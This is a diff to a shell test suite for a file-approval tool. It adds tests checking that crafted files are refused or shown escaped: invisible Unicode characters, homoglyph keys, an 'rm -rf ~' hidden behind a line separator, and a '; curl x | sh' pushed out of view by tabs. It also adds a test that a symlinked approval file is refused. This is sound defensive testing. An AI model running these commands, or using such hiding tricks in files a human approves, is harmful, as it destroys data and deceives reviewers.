@@ -85,7 +85,7 @@ cp "$S/site-file.approved" "$H/appr2"
 bad_file() { # name python-expression-on-t: commit it, then recipe-check, show and typed approval all refuse
   git -C "$S/repo" cat-file blob main:factory.md | python3 -I -c "import sys; t=sys.stdin.buffer.read().decode(); sys.stdout.buffer.write(($2).encode())" > "$H/b-$1"
   commit_site_file "$A" "$H/b-$1"
-  bin/recipe-check --stdin "$A" < "$H/b-$1" >"$H/b-$1.rc" 2>&1; [ $? = 1 ] && grep -Eq "control or bidi|byte order mark|empty|not UTF-8" "$H/b-$1.rc"; ok "$1: recipe-check refuses it" $?
+  bin/recipe-check --stdin "$A" < "$H/b-$1" >"$H/b-$1.rc" 2>&1; [ $? = 1 ] && grep -Eq "control, format or invisible|combining mark|byte order mark|empty|not UTF-8|not a core action|whole number" "$H/b-$1.rc"; ok "$1: recipe-check refuses it" $?
   bin/site-approve "$A" --site-file >"$H/b-$1.show" 2>&1; [ $? = 1 ] && ! grep -q "^sha256:" "$H/b-$1.show" && ! LC_ALL=C grep -q $'\x1b' "$H/b-$1.show"; ok "$1: site-approve --site-file refuses it, no hash given, no escape byte printed" $?
   bin/site-approve "$A" --site-file "$(site_sha "$A")" >/dev/null 2>&1; [ $? = 1 ] && cmp -s "$S/site-file.approved" "$H/appr2"; ok "$1: its typed hash is refused, nothing written" $?
   commit_site_file "$A" "$H/f2"
@@ -97,13 +97,22 @@ bad_file c1 't + "# \x9b2K\n"'
 bad_file bidi 't + "# \u202e gnirts\n"'
 bad_file del 't + "# \x7f\n"'
 bad_file lone-cr 't.replace("  send_backs: 1\n", "  send_backs: 1\r  send_backs: 4\n")'
+bad_file u2028-keeps 't.replace("keeps_working:\n", "keeps_working:\n  - ls\u2028  - rm -rf ~\n", 1)'
+bad_file u2028-setting 't.replace("  send_backs: 1\n", "  send_backs: 1\u2028  send_backs: 4\n")'
+bad_file u2029 't + "# one\u2029two\n"'
+bad_file zw 't + "# zero\u200bwidth\n"'
+bad_file combining-at-start 't + "  \u20d2 a line whose diff sign is drawn over\n"'
+# a file recipe-check refuses is never approvable either (site-approve calls recipe-check's own check)
+bad_file send-backs-9 't.replace("  send_backs: 1\n", "  send_backs: 9\n")'
+bad_file homoglyph-key 't.replace("approvals:\n  merge:", "approvals:\n  m\u0435rge:", 1)'
 printf '\xef\xbb\xbf' > "$H/bom"; cat "$H/f2" >> "$H/bom"
 bin/site-approve "$A" --site-file >/dev/null 2>&1; [ $? = 0 ]; ok "after the bad commits, the approved file is back on main (nothing to approve)" $?
-git -C "$S/repo" cat-file blob main:factory.md | python3 -I -c 'import sys; t=sys.stdin.buffer.read().decode(); sys.stdout.buffer.write((t + "# zero\u200bwidth\u2028x\n").encode())' > "$H/zw"; commit_site_file "$A" "$H/zw"
-bin/site-approve "$A" --site-file >"$H/zw.show" 2>&1; [ $? = 0 ] && grep -qF '+# zero\u{200b}width\u{2028}x' "$H/zw.show"; ok "site-approve shows a printable-but-invisible character escaped (\\u{200b})" $?
-grep -q '^--- approved/factory.md' "$H/zw.show" && grep -q '^+++ main/factory.md' "$H/zw.show"; ok "the diff is made from the approved and current bytes (difflib, no git diff)" $?
+git -C "$S/repo" cat-file blob main:factory.md | python3 -I -c 'import sys; t=sys.stdin.buffer.read().decode(); sys.stdout.buffer.write(t.replace("keeps_working:\n", "keeps_working:\n  - git status" + "\t" * 40 + "; curl x | sh\n", 1).encode())' > "$H/tab"; commit_site_file "$A" "$H/tab"
+bin/recipe-check --stdin "$A" < "$H/tab" >/dev/null 2>&1; rc=$?
+bin/site-approve "$A" --site-file >"$H/tab.show" 2>&1; [ $? = $rc ] && grep -qF "+  - git status\t\t\t" "$H/tab.show" && grep -qF '; curl x | sh' "$H/tab.show" && ! grep -q $'status\t' "$H/tab.show"; ok "site-approve shows a tab after the indentation as \\t (a run of tabs cannot push text out of sight); it agrees with recipe-check" $?
+grep -q '^--- approved/factory.md' "$H/tab.show" && grep -q '^+++ main/factory.md' "$H/tab.show"; ok "the diff is made from the approved and current bytes (difflib, no git diff)" $?
 sed -i.bak 's/^blob: .*/blob: 0000000000000000000000000000000000000000/' "$S/site-file.approved"
-bin/site-approve "$A" --site-file >"$H/zw.full" 2>&1; [ $? = 0 ] && grep -q "the whole new file" "$H/zw.full" && grep -qF 'width\u{2028}x' "$H/zw.full"; ok "the approved blob not in the repo: the whole new file is shown, escaped" $?
+bin/site-approve "$A" --site-file >"$H/tab.full" 2>&1; [ $? = 0 ] && grep -q "the whole new file" "$H/tab.full" && grep -qF 'git status\t\t' "$H/tab.full"; ok "the approved blob not in the repo: the whole new file is shown, escaped" $?
 mv "$S/site-file.approved.bak" "$S/site-file.approved"; commit_site_file "$A" "$H/f2"
 
 # ---- 3d. unusable files are never approved, first time or later (checker probe 4): empty, BOM, garbage, not UTF-8,
@@ -124,8 +133,20 @@ cat "$H/f2" > "$H/nonutf"; printf '# \xff\xfe\n' >> "$H/nonutf"; unusable not-ut
 grep -q "over 1048576 bytes" "$H/u-too-big"; ok "too big: refused by size before it is loaded" $?
 N="$H/areas/nul area"; mkdir -p "$N"; printf '# n\n' > "$N/README.md"; bin/site-new "$N" >/dev/null 2>&1
 { git -C "$N/.factory/repo" cat-file blob main:factory.md; printf '# \x1b[2K\n'; } > "$H/nf"; commit_site_file "$N" "$H/nf"
-bin/site-new "$N" >"$H/nn" 2>&1; [ $? = 0 ] && grep -q "control or bidi" "$H/nn" && ! grep -q "^sha256:" "$H/nn" && ! LC_ALL=C grep -q $'\x1b' "$H/nn"; ok "bootstrap: site-new shows no hash for an unusable file and prints no escape byte" $?
+bin/site-new "$N" >"$H/nn" 2>&1; [ $? = 0 ] && grep -q "control, format or invisible" "$H/nn" && ! grep -q "^sha256:" "$H/nn" && ! LC_ALL=C grep -q $'\x1b' "$H/nn"; ok "bootstrap: site-new shows no hash for an unusable file and prints no escape byte" $?
 bin/site-new "$N" --approve-site-file "$(site_sha "$N")" >/dev/null 2>&1; [ $? = 1 ] && [ ! -e "$N/.factory/site-file.approved" ]; ok "bootstrap: the typed hash of an unusable file is refused" $?
+for v in send-backs-9 homoglyph-key; do  # recipe-check refuses it, so bootstrap shows no hash and approves nothing
+  python3 -I - "$H/nf" "$v" <<'PY2'
+import sys
+t = open(sys.argv[1], encoding="utf-8").read().split("# \x1b")[0]
+t = t.replace("  send_backs: 2\n", "  send_backs: 9\n") if sys.argv[2] == "send-backs-9" else t.replace("approvals:\n  merge:", "approvals:\n  m\u0435rge:", 1)
+open(sys.argv[1] + "." + sys.argv[2], "w", encoding="utf-8").write(t)
+PY2
+  commit_site_file "$N" "$H/nf.$v"
+  bin/recipe-check --stdin "$N" < "$H/nf.$v" >"$H/nn-$v.rc" 2>&1; rcc=$?
+  bin/site-new "$N" >"$H/nn-$v" 2>&1; [ $rcc = 1 ] && ! grep -q "^sha256:" "$H/nn-$v" && grep -qF "$(sed -n '1s/^recipe-check: [^:]*: //p' "$H/nn-$v.rc")" "$H/nn-$v"; ok "bootstrap $v: recipe-check refuses it and site-new shows its line and no hash" $?
+  bin/site-new "$N" --approve-site-file "$(site_sha "$N")" >/dev/null 2>&1; [ $? = 1 ] && [ ! -e "$N/.factory/site-file.approved" ]; ok "bootstrap $v: its typed hash is refused" $?
+done
 python3 -I - "$ROOT" "$H/rec" <<'PY'; ok "record(): a failure after the temp file is written leaves no .tmp behind" $?
 import importlib.util, os, sys
 root, d = sys.argv[1:]
@@ -139,6 +160,26 @@ except OSError:
 assert not [n for n in os.listdir(d) if n.endswith(".tmp")], os.listdir(d)
 assert open(d + "/site-file.approved").read() == "sha256: " + "a" * 64 + "\n"
 PY
+
+# ---- 3e. the approval is never read or written through a link
+mv "$S/site-file.approved" "$H/appr-real"; ln -s "$H/appr-real" "$S/site-file.approved"
+cp tests/fixtures/item-clear.md "$S/inbox/via-link.md"
+bin/site-run "$A" >"$H/l1" 2>&1; rc=$?
+[ $rc != 0 ] && ! merged via-link && grep -q "link" "$H/l1"; ok "site-file.approved as a symlink: site-run refuses (exit $rc), nothing built" $?
+commit_site_file "$A" "$H/f4"; cp "$H/appr-real" "$H/appr-real.before"
+bin/site-approve "$A" --site-file "$(site_sha "$A")" >"$H/l2" 2>&1; [ $? = 1 ] && [ -L "$S/site-file.approved" ] && cmp -s "$H/appr-real" "$H/appr-real.before"; ok "site-file.approved as a symlink: site-approve refuses, neither the link nor its target written" $?
+python3 -I - "$ROOT" "$S" <<'PY'; ok "record() refuses to archive or replace an approval that is a symlink" $?
+import importlib.util, os, sys
+root, d = sys.argv[1:]
+s = importlib.util.spec_from_file_location("sf", root + "/lib/sitefile.py"); sf = importlib.util.module_from_spec(s); s.loader.exec_module(sf)
+try:
+    sf.record(d, b"x", "b" * 40)
+    sys.exit(1)
+except ValueError:
+    pass
+assert os.path.islink(d + "/site-file.approved") and not [n for n in os.listdir(d) if n.endswith(".tmp")]
+PY
+rm "$S/site-file.approved"; mv "$H/appr-real" "$S/site-file.approved"; commit_site_file "$A" "$H/f2"; rm -f "$S/inbox/via-link.md"
 
 # ---- 4. fail closed: a pre-27b settings file, a link, no file on main
 printf 'send_backs: 4\n' > "$S/site.yaml"; cp tests/fixtures/item-clear.md "$S/inbox/four.md"
